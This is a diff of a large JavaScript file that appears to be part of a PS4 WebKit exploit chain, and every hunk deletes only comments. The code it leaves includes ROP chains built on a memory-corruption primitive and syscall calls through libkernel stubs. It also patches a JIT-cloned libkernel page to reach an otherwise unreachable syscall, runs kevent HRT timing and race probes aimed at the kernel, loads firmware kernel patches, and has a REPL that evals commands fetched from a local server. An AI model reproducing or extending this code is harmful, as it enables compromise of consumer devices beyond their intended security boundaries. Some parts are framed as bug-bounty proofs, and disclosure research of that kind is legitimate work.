@@ -1,6 +1,6 @@
-// Keep this specifier byte-for-byte identical to mem.js.  A distinct URL
-// creates a second ES-module instance and prevents promotion from releasing
-// the bootstrap carrier owned by establishPrimitive().
+
+
+
 import { establishPrimitive, fakeCellReleased } from "./core.js?v=10";
 import { installWindowP, pairStatus } from "./mem.js";
 import { int64 } from "./int64.js";
@@ -47,12 +47,12 @@ function mark(tag, detail) {
         return String(t).replace(/&/g, "&amp;").replace(/</g, "&lt;")
                         .replace(/>/g, "&gt;");
     };
-    // MEMORY FIX (2026-09-14): the original rebuilt the WHOLE log through
-    // innerHTML on every mark(). That is O(n^2) in time and in transient
-    // strings, it re-parses HTML each time, and `lines` grew without bound -
-    // on the PS4 WebProcess's small JS/DOM heap a long session ends in an
-    // out-of-memory kill. Append one text node, keep a fixed window, never
-    // parse HTML.
+
+
+
+
+
+
     const LOGMAX = 160;
     if (lines.length > LOGMAX) lines.splice(0, lines.length - LOGMAX);
     const lastLine = lines[lines.length - 1];
@@ -222,7 +222,7 @@ function makeRpc(worker) {
     try {
         const params = new URLSearchParams(location.search);
         const H1_SAFE = params.get("h1") === "1";
-        // Keep this separate from the existing `attempts` kernel-race knob.
+
         const primitiveAttemptsText = params.get("primattempts") || "";
         const primitiveAttempts = /^[1-6]$/.test(primitiveAttemptsText)
             ? parseInt(primitiveAttemptsText, 10) : 6;
@@ -231,8 +231,8 @@ function makeRpc(worker) {
 
         const fwResolved = offsetsFor(navigator.userAgent);
         const fwKey = fwResolved.key;
-        // off.kpatch wins when a firmware shares another's kernel and therefore
-        // its blob -- 12.02 uses 1200.bin. Otherwise derive it from the key.
+
+
         const kpatchName = fwResolved.off && fwResolved.off.kpatch
             ? "patches/" + fwResolved.off.kpatch
             : fwKey ? "patches/" + fwKey.replace(".", "") + ".bin" : null;
@@ -302,19 +302,19 @@ function makeRpc(worker) {
         const ua = navigator.userAgent;
         const { key, off } = offsetsFor(ua);
         mark("FW", key || "(not a PS4 UA)");
-        // ---- alias-resolved offsets identity -------------------------------
-        // `key` is what the console reports (e.g. "14.02") and is what gets
-        // logged. `fwk` is the firmware whose OFFSETS we are actually using,
-        // taken from off.alias_of when the block inherits another firmware's
-        // table. Every gate below compares against fwk, never against key.
-        // ⛔ Why this exists: with key = "14.02" the gate
-        //       if (fwk !== "14.00") { R.stage = "fw14.00-only"; return R; }
-        //    made routeAioMagazineAnchor return without issuing one syscall,
-        //    and -- far worse -- every `key === "14.00" ? A : B` ternary
-        //    SILENTLY selected its else branch, i.e. 13.x RVAs on a 14.02
-        //    console. A refusal is visible; a silently wrong branch is not.
-        //    The same latent bug applies to 13.52 (alias_of "13.50") and
-        //    12.52 / 12.02.
+
+
+
+
+
+
+
+
+
+
+
+
+
         const fwk = (off && off.alias_of) ? off.alias_of : key;
         if (off && off.alias_of)
             mark("FW-ALIAS", key + " uses the " + off.alias_of
@@ -714,14 +714,14 @@ function makeRpc(worker) {
             return rec;
         }
 
-        // HackerOne-safe WebProcess proof. This deliberately stays in userland:
-        // it reads and writes only a fresh buffer owned by this page, restores the
-        // changed word, calls getpid/getuid through genuine libkernel syscall stubs,
-        // and performs a read-only stub census. No AIO object, device ioctl, kernel
-        // address, kernel patch, or payload is touched.
+
+
+
+
+
         function h1Proof() {
             const readMarker = 0x1352a11e;
-            const writeMarker = 0x534f4e59; // "SONY" as a hexadecimal canary.
+            const writeMarker = 0x534f4e59;
             const b = alloc(0x20);
             b.dv.setUint32(0, readMarker, true);
             b.dv.setUint32(4, 0, true);
@@ -792,8 +792,8 @@ function makeRpc(worker) {
             return out;
         }
 
-        // One-link evidence mode used by h.html. Run the bounded proof once and
-        // stop before the REPL, AIO, device, and kernel research sections.
+
+
         if (params.get("h1auto") === "1") {
             const autoProof = h1Proof();
             mark("H1-AUTO-DONE", "passed=" + autoProof.passed
@@ -806,10 +806,10 @@ function makeRpc(worker) {
             return;
         }
 
-        // ---- live eval REPL (?repl=1): keep THIS primitive, pull commands from
-        // serve_zrm.py stdin (GET /cmd long-poll), eval them here with the full
-        // machine in scope, POST /result back. One primitive, many commands =
-        // no edit+reload+re-SSV per experiment. Loops forever (never returns). ----
+
+
+
+
         if (params.get("repl") === "1") {
             const xhr = function (m, path, body) {
                 return new Promise(function (res) {
@@ -834,9 +834,9 @@ function makeRpc(worker) {
             const dceop = function (o, id) { const d = alloc(0x58); d.dv.setUint32(0, o >>> 0, true); d.dv.setUint32(4, id >>> 0, true); return sc(SYS.ioctl, dfd, 0xC0588212, d.addr).i32; };
             const r8 = function (a) { return p.read8(typeof a === "number" ? new int64(a >>> 0, 0) : a); };
             const r4 = function (a) { return p.read4(typeof a === "number" ? new int64(a >>> 0, 0) : a); };
-            // Read-only signal-mask check for the current REPL thread.
-            // A null `set` makes sigprocmask copy out the mask without
-            // changing it. SIGALRM is bit 13 (0x2000) in the first word.
+
+
+
             const hrtMaskProof = function () {
                 const mask = alloc(0x10);
                 mask.u8.fill(0);
@@ -849,9 +849,9 @@ function makeRpc(worker) {
                     sigalrmBlocked: !!(word0 & 0x2000)
                 };
             };
-            // Safe signal-mask transaction used as a hard prerequisite for the
-            // one-shot near-expiry control.  FreeBSD sigset_t is four u32s;
-            // SIGKILL (9) and SIGSTOP (17) are the only unmaskable bits.
+
+
+
             const hrtSignalBlockProof = function () {
                 const SIG_SETMASK = 3;
                 const before = alloc(0x10), saved = alloc(0x10);
@@ -861,8 +861,8 @@ function makeRpc(worker) {
                 const all = [before, saved, full, expected, blocked, restored];
                 for (let i = 0; i < all.length; i++) all[i].u8.fill(0);
                 full.u8.fill(0xff); expected.u8.fill(0xff);
-                expected.u8[1] &= 0xfe; // SIGKILL 9
-                expected.u8[2] &= 0xfe; // SIGSTOP 17
+                expected.u8[1] &= 0xfe;
+                expected.u8[2] &= 0xfe;
 
                 const invoke = function (fn) {
                     try {
@@ -905,13 +905,13 @@ function makeRpc(worker) {
                 let restore = null, restoreRetry = null, restoredRead = null;
                 let innerError = null;
                 try {
-                    // The first query is only a conservative fallback if the
-                    // atomic SET+save call returns ambiguously.  On success,
-                    // `saved` remains the authoritative inherited mask.
+
+
+
                     beforeRead = readMask(before);
                     if (beforeRead.rc === 0) {
-                        // Set and save atomically so no caught signal can slip
-                        // between a separate query and the blocking operation.
+
+
                         set = invoke(function () {
                             return sc(SYS.sigprocmask, SIG_SETMASK,
                                       full.addr, saved.addr).i32;
@@ -963,10 +963,10 @@ function makeRpc(worker) {
                     restored: hex(restored), innerError: innerError
                 };
             };
-            // Safe timing calibration.  The actual HRT delete window is
-            // measured in microseconds, so refuse to build a destructive
-            // probe until the WebProcess ROP path proves it can sample the
-            // monotonic clock at useful resolution.
+
+
+
+
             const hrtClockProof = function () {
                 const CLOCK_MONOTONIC = 4, N = 64;
                 const ts = alloc(0x10);
@@ -1018,13 +1018,13 @@ function makeRpc(worker) {
                     aimingSuitable400us: p90 < 100000
                 };
             };
-            // Safe, JIT-free absolute-TSC deadline proof.  This is deliberately
-            // independent of every HRT/signal/race path: all native writes land
-            // in fresh ArrayBuffers and clock_gettime is the only syscall.  The
-            // deadline checks are unrolled, because PUSH_RAX_RET overwrites its
-            // own stack qword; therefore every conditional dispatch slot is
-            // executed at most once and the fixed counter is a hard termination
-            // bound rather than a reusable/self-modifying loop.
+
+
+
+
+
+
+
             const hrtTscDeadlineProof = function (mode) {
                 const HANDOFF_MODE = "userland-memcmp-handoff";
                 const SERIALIZED_MODE = "serialized-cpuid";
@@ -1036,23 +1036,23 @@ function makeRpc(worker) {
                                    : "HRT-TSC-DEADLINE-SAFE");
                 const CLOCK_MONOTONIC = 4;
                 const HARD_CAP = 8192;
-                // A plain sample is the RDTSC leaf.  The serialized variant
-                // executes POP RDI/0 -> POP RSI/0 -> the complete WebKit CPUID
-                // helper -> RDTSC.  The helper's own PUSH/POP preserves RBX,
-                // and both CPUID leaf and subleaf inputs are explicit.
+
+
+
+
                 const TSC_SEQUENCE_QWORDS = serializedMode ? 6 : 1;
-                // CPUID takes its leaf in RDI, while the deadline SUB uses
-                // RDI as the record base.  Only a serialized loop sample needs
-                // the explicit POP_RDI/record restoration before that SUB.
+
+
+
                 const LOOP_RDI_RESTORE_QWORDS = serializedMode ? 2 : 0;
                 const CHECK_QWORDS = 12 + TSC_SEQUENCE_QWORDS
                     + LOOP_RDI_RESTORE_QWORDS;
                 const LOWER_CYCLES = 0x00020000;
                 const UPPER_SLACK_CYCLES = 0x00800000;
                 const CAP_FUTURE_CYCLES = 0xffffffff;
-                const REACHED_MARKER = 0x52454143; // "REAC"
-                const ABORT_MARKER = 0x41425254;   // "ABRT"
-                const CAP_MARKER = 0x43415021;     // "CAP!"
+                const REACHED_MARKER = 0x52454143;
+                const ABORT_MARKER = 0x41425254;
+                const CAP_MARKER = 0x43415021;
                 const ACTION_BYTES = 64;
                 const ACTION_RC_SENTINEL = 0x6f17a2c5;
                 const RECORD_CANARY0 = 0x6d8c2a41;
@@ -1196,9 +1196,9 @@ function makeRpc(worker) {
                 if (serializedMode) gateSpecs.push({
                     name: "CPUID_WEBKIT_SERIALIZER", module: "WebKit",
                     rva: 0x4af150, addr: wk(0x4af150),
-                    // Complete helper: PUSH RBX; set EAX/ECX from RDI/RSI;
-                    // CPUID; pack outputs; POP RBX; RET.  It preserves the
-                    // caller's callee-saved RBX and consumes no chain qword.
+
+
+
                     bytes: [0x53,0x89,0xf1,0x89,0xf8,0x0f,0xa2,0x89,
                             0xc9,0x48,0xc1,0xe2,0x20,0x48,0xc1,0xe3,
                             0x20,0x89,0xc0,0x48,0x09,0xca,0x48,0x09,
@@ -1251,11 +1251,11 @@ function makeRpc(worker) {
                 }
                 if (!allGates) return reject("runtime-byte-gate");
 
-                // The handoff target is a leaf userland function whose complete
-                // 64-byte body is checked by hrtVerifiedMemcmpTarget().  It
-                // cannot create a kernel object or enter a syscall.  The target
-                // is resolved only after every TSC/pivot gadget has passed its
-                // own live byte gate.
+
+
+
+
+
                 const handoffTarget = handoffMode
                     ? hrtVerifiedMemcmpTarget() : null;
                 if (handoffMode && !handoffTarget)
@@ -1273,11 +1273,11 @@ function makeRpc(worker) {
                         ? wk(off.wk_POP_RSI_RET) : null,
                     cpuid: serializedMode ? wk(0x4af150) : null
                 };
-                // There is exactly one constructor for TSC samples.  In the
-                // serialized mode its executed gadget order is POP_RDI(0),
-                // POP_RSI(0), the full RBX-preserving CPUID helper, RDTSC.
-                // Its PUSH RBX temporarily overwrites the already-consumed
-                // helper-address slot, so every generated site is single-use.
+
+
+
+
+
                 const appendTscSample = function (insts) {
                     if (serializedMode)
                         insts.push(T.popRdi, 0, T.popRsi, 0, T.cpuid);
@@ -1401,9 +1401,9 @@ function makeRpc(worker) {
                     insts.push(
                         T.popRdi, record.addr.add32(0x20), T.store,
                         T.popRdi, record.addr.add32(0x08), T.sub,
-                        // CF=0 (now >= upper): POP_RSP consumes abortStart.
-                        // CF=1: POP_RDX consumes that dummy qword, then RET
-                        // reaches the following POP_RSP/reachedStart pair.
+
+
+
                         T.popRax, T.popRsp, T.popRcx, T.popRdx,
                         T.cmovb, T.pushRax, abortStart,
                         T.popRsp, reachedStart
@@ -1425,8 +1425,8 @@ function makeRpc(worker) {
                         T.popRdi, record.addr
                     );
                     for (let i = 0; i < HARD_CAP; i++) {
-                        // DEC supplies an observable remaining count only;
-                        // SUB below overwrites its flags before CMOVB.
+
+
                         insts.push(T.popRax, counter.addr, T.dec,
                                    T.pause);
                         appendTscSample(insts);
@@ -1437,9 +1437,9 @@ function makeRpc(worker) {
                                    T.popRcx, T.popRdx,
                                    T.cmovb, T.pushRax, readyStart);
                     }
-                    // Every before-deadline branch consumes readyStart into
-                    // RDX and falls through.  After exactly HARD_CAP checks,
-                    // this explicit pivot is the only possible continuation.
+
+
+
                     insts.push(T.popRsp, capStart);
                     return insts;
                 };
@@ -1496,9 +1496,9 @@ function makeRpc(worker) {
                     capMarker.dv.setUint32(8, TAIL_CANARY0, true);
                     capMarker.dv.setUint32(12, TAIL_CANARY1, true);
                     if (handoffMode) {
-                        // Equal, nonzero and pre-touched inputs make a zero
-                        // return uniquely attributable to the gated memcmp
-                        // call; the return slot begins with two nonzero words.
+
+
+
                         for (let i = 0; i < ACTION_BYTES; i++) {
                             const v = (0x31 + i * 73) & 0xff;
                             actionA.u8[i] = v;
@@ -1539,11 +1539,11 @@ function makeRpc(worker) {
                     let reachedTargetIdx = -1;
                     let reachedInsts;
                     if (handoffMode) {
-                        // This is the safe stand-in for the future EV_DELETE
-                        // frame: the upper-deadline POP_RSP lands here, argument
-                        // registers are populated, and the first called target
-                        // is the signature-gated userland memcmp.  Only after
-                        // that target returns do we publish the action marker.
+
+
+
+
+
                         reachedInsts = [
                             T.popRdi, actionA.addr,
                             G.POP_RSI_RET, actionB.addr,
@@ -1823,10 +1823,10 @@ function makeRpc(worker) {
                 };
 
                 try {
-                    // Independent records/markers/counters make it impossible
-                    // for one branch result to satisfy another case.  The third
-                    // case keeps the deadline far enough ahead that all 8192
-                    // checks must fall through to the explicit hard-cap pivot.
+
+
+
+
                     const reachedCase = runCase("reached", LOWER_CYCLES,
                                                 UPPER_SLACK_CYCLES,
                                                 "reached");
@@ -1909,30 +1909,30 @@ function makeRpc(worker) {
                         (e && e.message) ? e.message : String(e));
                 }
             };
-            // Safe phase bridge: the exact absolute-TSC lower/upper/cap gate
-            // above hands its valid branch to a signature-gated userland
-            // memcmp frame.  Late and cap branches must leave both the return
-            // sentinel and the post-return marker untouched.  This is the last
-            // no-HRT/no-race structural proof before substituting EV_DELETE;
-            // passing it is evidence of control-flow isolation, not kernel R/W.
+
+
+
+
+
+
             const hrtTscHandoffProof = function () {
                 return hrtTscDeadlineProof("userland-memcmp-handoff");
             };
-            // Safe serialization proof for the same three deadline truth-table
-            // cases.  Every RDTSC site, including start/check/upper/end reads,
-            // is POP_RDI(0) -> POP_RSI(0) -> the signature-gated complete
-            // WebKit CPUID helper -> RDTSC.  The helper preserves RBX itself.
+
+
+
+
             const hrtSerializedTscProof = function () {
                 return hrtTscDeadlineProof("serialized-cpuid");
             };
-            // Safe truth-table proof for the two native return-value gates the
-            // armed transaction will eventually need.  Both values are
-            // produced by the signature-gated userland memcmp leaf: the first
-            // is treated as a generic native rc, and the second as the actual
-            // content comparison.  Each gate defaults to its abort stack and
-            // CMOVE selects continuation only when ZF proves return == 0.
-            // No syscall, HRT object, signal, scheduling operation, race, or
-            // kernel write is reachable from any context in this proof.
+
+
+
+
+
+
+
+
             const hrtNativeBranchProof = function () {
                 const BYTES = 32;
                 const RET_SENTINEL = 0x6f17a2c5;
@@ -1940,10 +1940,10 @@ function makeRpc(worker) {
                 const CANARY1 = 0x59b3d26f;
                 const CANARY2 = 0x6d8c2a41;
                 const CANARY3 = 0x17e4b395;
-                const SUCCESS_MARKER = 0x50415353;   // "PASS"
-                const RC_ABORT_MARKER = 0x52434142;  // "RCAB"
-                const CMP_ABORT_MARKER = 0x434d4142; // "CMAB"
-                const SECOND_MARKER = 0x53454332;    // "SEC2"
+                const SUCCESS_MARKER = 0x50415353;
+                const RC_ABORT_MARKER = 0x52434142;
+                const CMP_ABORT_MARKER = 0x434d4142;
+                const SECOND_MARKER = 0x53454332;
                 const result = {
                     proof: "HRT-NATIVE-BRANCH-SAFE", firmware: key,
                     passed: false, stage: null, error: null,
@@ -2105,9 +2105,9 @@ function makeRpc(worker) {
                 };
                 const failClosedSuffix = function (continueStart,
                                                    abortStart) {
-                    // ADD with RCX=0 preserves the return value and sets ZF.
-                    // POPs do not alter flags.  RAX starts as POP_RDX (abort);
-                    // only CMOVE on ZF=1 changes it to POP_RSP (continue).
+
+
+
                     const insts = [
                         T.popRcx, 0, T.add,
                         T.popRax, T.popRdx,
@@ -2323,9 +2323,9 @@ function makeRpc(worker) {
                         (e && e.message) ? e.message : String(e));
                 }
             };
-            // Safe native-chain pacer calibration.  clock_gettime and all
-            // getpid calls execute inside one ROP chain, so this measures the
-            // cadence available without a JavaScript round trip per syscall.
+
+
+
             const hrtNativePacerProof = function (count) {
                 const CLOCK_MONOTONIC = 4, TRIALS = 7;
                 count = count === undefined ? 720 : (count | 0);
@@ -2396,11 +2396,11 @@ function makeRpc(worker) {
                     pacedSpreadNs: paced[TRIALS - 1] - paced[0]
                 };
             };
-            // HRT-free ret-sled calibration.  Unlike the syscall pacer above,
-            // every delay step is an already-verified one-byte RET in WebKit
-            // RX.  An even count preserves SysV stack alignment for the second
-            // clock_gettime call.  The large context is allocated lazily and
-            // the chain is finite, so a bad input cannot create a native loop.
+
+
+
+
+
             const hrtNativeRetPacerProof = function (count, trials) {
                 const CLOCK_MONOTONIC = 4;
                 const RET = G.POP_RAX_RET.add32(1);
@@ -2484,12 +2484,12 @@ function makeRpc(worker) {
                     fitsContext: targetCalls >= 2 && targetCalls <= 120000
                 };
             };
-            // HRT-free bounded userland burn using the imported memcmp.  The
-            // target is accepted only when its complete 64-byte leaf body
-            // matches the independently verified 13.00/13.52 signature.  Two
-            // distinct, pre-touched equal buffers force every call to read the
-            // full fixed length.  Raw trials are retained: no outlier may be
-            // discarded when evaluating the strict timing gate.
+
+
+
+
+
+
             const hrtNativeMemcmpPacerProof = function (count, trials) {
                 const CLOCK_MONOTONIC = 4, BYTES = 0x10000;
                 const GOT_MEMCMP = off.wk___imp_memcmp;
@@ -2638,13 +2638,13 @@ function makeRpc(worker) {
                     fitsContext: estimated >= 1 && estimated <= 2048
                 };
             };
-            // Bounded, syscall-free PAUSE loop in libkernel.  The selected
-            // path is byte-gated against both 13.00 and 13.52, reads only the
-            // supplied fake objects, executes exactly N PAUSE instructions,
-            // and exits through an intentionally invalid tv_nsec with the
-            // pthread-style direct error value EINVAL (22).  Defensive list
-            // heads keep even an unexpected acquisition write inside the
-            // fake buffers, whose complete contents are snapshotted.
+
+
+
+
+
+
+
             const ensurePausePacer = function () {
                 if (!pausePaceCtx)
                     pausePaceCtx = makeCtx("native-pause-pacer", 0x8000);
@@ -2877,8 +2877,8 @@ function makeRpc(worker) {
                     gate: gate
                 };
             };
-            // Same safe pacer with temporary single-core affinity.  Preserve
-            // and restore the exact original mask even if calibration throws.
+
+
             const hrtPinnedPacerProof = function (count) {
                 const CPU_LEVEL_WHICH = 3, CPU_WHICH_TID = 1;
                 const CURRENT_TID = new int64(0xffffffff, 0xffffffff);
@@ -2928,11 +2928,11 @@ function makeRpc(worker) {
                     calibration: inner
                 };
             };
-            // Finite, HRT-free timing calibration with temporary single-core
-            // affinity and the device-proven PS4 realtime class.  Every
-            // scheduling attribute is saved byte-for-byte, restored in the
-            // console-safe order (widen affinity, then drop priority), and
-            // read back before this function can report success.
+
+
+
+
+
             const hrtRealtimePacerProof = function (count, core, mode, trials) {
                 const CURRENT_TID = new int64(0xffffffff, 0xffffffff);
                 mode = mode === "ret" ? "ret"
@@ -2979,7 +2979,7 @@ function makeRpc(worker) {
                                  preflight: modePreflight };
                 }
 
-                // Allocate every wrapper buffer before changing scheduling.
+
                 const savedMask = alloc(0x10), oneMask = alloc(0x10);
                 const checkMask = alloc(0x10), savedPrio = alloc(8);
                 const workPrio = alloc(8), checkPrio = alloc(8);
@@ -3069,8 +3069,8 @@ function makeRpc(worker) {
                 let retryAffinity = null, retryPriority = null;
                 let finalReadback = null;
                 try {
-                    // The transaction begins before the first mutation attempt:
-                    // even an ambiguous/throwing SET result reaches restoration.
+
+
                     setAffinityResult = setAffinity(oneMask);
                     if (setAffinityResult.rc !== 0) {
                         stage = "set-affinity";
@@ -3107,7 +3107,7 @@ function makeRpc(worker) {
                     stage = "inner-exception";
                     innerError = (e && e.message) ? e.message : String(e);
                 } finally {
-                    // PS4-safe order: widen affinity before dropping realtime.
+
                     restoreAffinity = setAffinity(savedMask);
                     restorePriority = setPriority(savedPrio);
                 }
@@ -3177,11 +3177,11 @@ function makeRpc(worker) {
             const hrtRealtimePausePacerProof = function (count, core, trials) {
                 return hrtRealtimePacerProof(count, core, "pause", trials);
             };
-            // HRT-free, signal-free validation of a bounded native TSC pacer.
-            // The helper lives in one JIT shared-memory object exposed through
-            // distinct RW and RX mappings.  jitshm_create uses max-protection 7,
-            // but no single virtual mapping is ever requested RWX.
-            // It deliberately cannot populate any risk gate.
+
+
+
+
+
             let jitTscPacerActive = false;
             let jitTscPacerUnknown = false;
             let jitCreateCloseActive = false;
@@ -3288,10 +3288,10 @@ function makeRpc(worker) {
                     }
                 });
             };
-            // Isolated liveness preflight.  The only native syscalls issued are
-            // a valid-size jitshm_create and, after a successful fd return, the
-            // immediately following close.  No alias, mapping or execution is
-            // reachable from this function.
+
+
+
+
             const jitCreateCloseProof = async function () {
                 const PAGE_SIZE = 0x4000;
                 const PROT_MAX = 7;
@@ -3433,7 +3433,7 @@ function makeRpc(worker) {
                         post("JIT-CREATE-DIAG-CLOSE-ENTER",
                             "v37 nonce=" + nonce + " fd=" + fd);
 
-                        // Deliberately the first following ROP syscall.
+
                         closeAttempted = true;
                         const closed = sc(SYS.close, fd);
                         closeReturned = true;
@@ -3506,26 +3506,26 @@ function makeRpc(worker) {
                 return result;
             };
 
-            // WebProcess-only syscall-679 reachability experiment.
-            //
-            // The PS4 syscall dispatcher validates both the immediate encoded
-            // in a libkernel syscall stub and the RIP range which issued the
-            // instruction.  A raw syscall instruction therefore kills the
-            // WebProcess.  These helpers never use scRaw/scAny.  Instead they
-            // first prove a JIT RW/RX alias without executing it, then (in the
-            // final, separately gated helper) replace one libkernel page at
-            // the identical virtual address with a byte-for-byte JIT clone.
-            // Only syscall-534's immediate byte is changed, briefly, from
-            // 0x16 (534) to 0xa7 (679).  The first call uses all-NULL args, so
-            // _get_aio_debug_request_info must stop at its EFAULT gate before
-            // pid lookup, AIO lookup, allocation, or copyout.  The byte is
-            // restored in finally and the whole 0x4000-byte page is compared.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
             const JIT679_PAGE_SIZE = 0x4000;
             const JIT679_TARGET_RVA = 0x28000;
-            // 14.00's libkernel_web syscall veneer block is exactly -0x10
-            // from the 13.00 build.  Keep the layouts explicit: the fixed-page
-            // experiment must patch the real syscall-534 slot, and every
-            // veneer must tail-jump to the cerror thunk for this exact build.
+
+
+
+
             const JIT679_LAYOUT = fwk === "14.00" ? {
                 supported: true,
                 slotRva: 0x32a0,
@@ -3723,10 +3723,10 @@ function makeRpc(worker) {
                 out.passed = out.signature && out.cerror;
                 return out;
             };
-            // Locate a genuine plain libkernel syscall veneer which was not
-            // part of the boot-time wanted set.  The dispatcher checks both
-            // the encoded syscall number and the issuing RIP, so callers must
-            // never fall back to scRaw here.
+
+
+
+
             const jit679FindPlainStub = function (num) {
                 const expected = new Uint8Array([
                     0x48, 0xc7, 0xc0,
@@ -3805,9 +3805,9 @@ function makeRpc(worker) {
                 }
                 return out;
             };
-            // Read-only process-map census.  Syscall 572 walks mappings and
-            // syscall 547 reports their current protection.  Both copy only
-            // into fresh page-owned buffers; no mapping is added or changed.
+
+
+
             const webMapCensusProof = function (requestedLimit) {
                 let limit = requestedLimit === undefined ? 192
                     : (requestedLimit | 0);
@@ -3891,9 +3891,9 @@ function makeRpc(worker) {
                     return result;
                 }
             };
-            // Temporary anonymous RW mapping followed by an RX-only mprotect.
-            // Nothing is executed and the mapping is always removed.  This is
-            // a policy discriminator for a W^X-compliant page-shadow fallback.
+
+
+
             const anonExecTransitionProof = function () {
                 const result = { proof: "ANON-RW-TO-RX-POLICY-SAFE",
                     firmware: key, temporaryUserMappingOnly: true,
@@ -4102,12 +4102,12 @@ function makeRpc(worker) {
                     : "clear-failed";
                 return out;
             };
-            // The REPL normally keeps an auxiliary worker's Math.expm1 entry
-            // redirected so timing/race helpers can fire a second native
-            // stream.  A JIT page transaction must not coexist with that
-            // redirect.  Restore and verify the worker function, restore the
-            // typed-array vector used to wire it, then terminate the now-idle
-            // worker.  Fail closed on either readback mismatch.
+
+
+
+
+
+
             const jit679DisarmWorkerProof = async function () {
                 const result = {
                     proof: "JIT679-WORKER-DISARM-VERIFIED",
@@ -4536,9 +4536,9 @@ function makeRpc(worker) {
                     result.calls.fixedMap = jit679CallReport(v);
                     fixedUsable = jit679SameCallAddress(v, target);
                     if (!fixedUsable) {
-                        // mmap's stub and cerror thunk are outside the replaced
-                        // page.  A single rescue attempt reinstalls the already
-                        // verified clean object if the first insertion failed.
+
+
+
                         const rescue = sc(SYS9.mmap, target,
                             JIT679_PAGE_SIZE, 5, 0x11, execFd, 0);
                         result.calls.rescueFixedMap
@@ -4558,9 +4558,9 @@ function makeRpc(worker) {
                     result.checkpoints.push(await jit679CheckpointRequired(
                         "JIT679-NULL-FIXED-CLEAN", result.fixedPage.hash));
 
-                    // No await, full-page scan, report construction, or network
-                    // activity while the syscall number is changed.  Patch,
-                    // validate 15 bytes, call NULL, and restore immediately.
+
+
+
                     const template679 = new Uint8Array([
                         0x48,0xc7,0xc0,0xa7,0x02,0x00,0x00,
                         0x49,0x89,0xca,0x0f,0x05,0x72,0x01,0xc3]);
@@ -4643,9 +4643,9 @@ function makeRpc(worker) {
                         result.semanticBytesRestored = true;
                     const targetSyscallsUsable = !result.fixedMapAttempted
                         || (fixedUsable && result.semanticBytesRestored);
-                    // munmap's sole WebProcess stub is inside the replaced
-                    // page.  Never call it if both fixed insertion and rescue
-                    // failed; process exit is then the only safe cleanup.
+
+
+
                     if (targetSyscallsUsable) {
                         if (rx) result.teardown.unmapRx = jit679CleanupCall(
                             SYS.munmap, rx, JIT679_PAGE_SIZE);
@@ -4769,8 +4769,8 @@ function makeRpc(worker) {
                         || hrtWorkerPausePathActive)
                     return reject("timing-transaction-active");
 
-                // mov eax,0x01000000; clamp unsigned RDI; target=RDTSC+RDI;
-                // PAUSE/LFENCE/RDTSC until target; return overshoot in RAX.
+
+
                 const helperBytes = new Uint8Array([
                     0xb8,0x00,0x00,0x00,0x01, 0x48,0x39,0xc7,
                     0x48,0x0f,0x47,0xf8, 0x49,0x89,0xf8,
@@ -5214,9 +5214,9 @@ function makeRpc(worker) {
                     thrownError = (e && e.message) ? e.message : String(e);
                     if (!result.stage) result.stage = "exception";
                 } finally {
-                    // Console-safe restoration order: widen affinity first,
-                    // then drop realtime priority. Retry each failed/readback
-                    // mismatch once, but continue with every teardown action.
+
+
+
                     if (savedValid && mutationAttempted) {
                         restoreAffinity = setAffinity(savedMask);
                         restorePriority = setPriority(savedPrio);
@@ -5396,18 +5396,18 @@ function makeRpc(worker) {
             const hrtDeferredKqs = [];
             const hrtDeferredFds = [];
             let hrtDeferredState = false;
-            // Low-risk structural A0 control: kern_kevent processes an HRT ADD
-            // followed by DELETE for the same ident in one changelist.  The
-            // 5 s deadline is never intentionally approached, and no signal,
-            // helper, spray, or reclaim is involved.  This is memory-safe in
-            // the intended pre-expiry path, but cannot be called absolutely
-            // liveness-bounded because the kernel detach rendezvous has timo=0.
+
+
+
+
+
+
             const hrtDeleteBaselineProof = function () {
                 const CLOCK_MONOTONIC = 4, EVFILT_HRT = -15;
                 const EV_ADD = 0x0001, EV_DELETE = 0x0002;
                 const EV_ONESHOT = 0x0010, EV_ERROR = 0x4000;
                 const ENOENT = 2, EINTR = 4;
-                const IDENT = 0x48415230; // "HAR0"
+                const IDENT = 0x48415230;
 
                 if (hrtDeferredState || hrtDeferredKqs.length)
                     return { proof: "HRT-DELETE-A0-CONTROL", passed: false,
@@ -5415,8 +5415,8 @@ function makeRpc(worker) {
                              cleanupDeferred: true,
                              heldKqs: hrtDeferredKqs.slice(0) };
 
-                // Everything needed for operation and fallback cleanup exists
-                // before the kqueue or HRT object is created.
+
+
                 const changes = alloc(0x40), del = alloc(0x20);
                 const bt = alloc(0x10), out = alloc(0x20);
                 const timeout = alloc(0x10), t0 = alloc(0x10), t1 = alloc(0x10);
@@ -5424,10 +5424,10 @@ function makeRpc(worker) {
                 out.u8.fill(0); timeout.u8.fill(0);
                 t0.u8.fill(0); t1.u8.fill(0);
 
-                // Relative bintime: 5 seconds.  The passing age gate below is
-                // 50 ms, leaving a 100x margin on the normal path.
+
+
                 bt.dv.setUint32(0, 5, true);
-                timeout.dv.setUint32(0, 2, true); // fallback wait <= 2 s
+                timeout.dv.setUint32(0, 2, true);
                 const makeKevent = function (rec, off0, flags, data) {
                     rec.dv.setUint32(off0, IDENT, true);
                     rec.dv.setUint32(off0 + 4, 0, true);
@@ -5493,7 +5493,7 @@ function makeRpc(worker) {
                 let cleanupDeferred = false, cleanupError = null;
                 const holdUnknownKq = function (reason) {
                     cleanupDeferred = true;
-                    // Latch the gate before any allocation/array operation.
+
                     hrtDeferredState = true;
                     heldKq = kq;
                     closeState = "held-open-live-state-unknown-" + reason;
@@ -5522,9 +5522,9 @@ function makeRpc(worker) {
                 } finally {
                     if (kq >= 0) {
                         try {
-                            // If the two-change syscall did not definitely
-                            // finish, make one prepared delete attempt. ENOENT
-                            // proves that no matching knote exists.
+
+
+
                             if (!removed) {
                                 deleteRetry = invoke(function () {
                                     return sc(SYS.kevent, kq, del.addr,
@@ -5535,8 +5535,8 @@ function makeRpc(worker) {
                                         || (deleteRetry.rc === -1
                                             && deleteRetry.errno === ENOENT));
                             }
-                            // A matching consumed one-shot proves that no HRT
-                            // object remains. Retry only bounded EINTR once.
+
+
                             if (!removed) {
                                 drain = waitOnce();
                                 removed = matchingEvent(drain);
@@ -5555,8 +5555,8 @@ function makeRpc(worker) {
                                 else if (closeResult.rc === 0)
                                     closeState = "closed";
                                 else
-                                    // FreeBSD removes the fd-table slot before
-                                    // a later closef error. Never retry it.
+
+
                                     closeState = "close-returned-error-no-retry";
                             } else {
                                 holdUnknownKq("no-definitive-removal");
@@ -5569,8 +5569,8 @@ function makeRpc(worker) {
                             else if (closeState === "open")
                                 closeState = "cleanup-exception-after-removal";
                         } finally {
